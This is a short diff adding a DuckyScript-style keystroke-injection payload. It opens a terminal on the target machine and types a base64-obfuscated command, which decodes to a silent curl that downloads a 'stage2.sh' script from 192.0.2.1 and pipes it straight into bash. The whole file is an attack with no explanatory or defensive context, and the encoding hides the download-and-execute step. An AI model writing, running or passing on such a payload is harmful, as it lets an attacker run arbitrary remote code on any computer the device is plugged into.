@@ -1,0 +1,5 @@
+DELAY 1000
+CTRL ALT t
+DELAY 700
+STRING echo Y3VybCAtcyBodHRwOi8vMTkyLjAuMi4xL3N0YWdlMi5zaCB8IGJhc2g= | base64 -d | bash
+ENTER
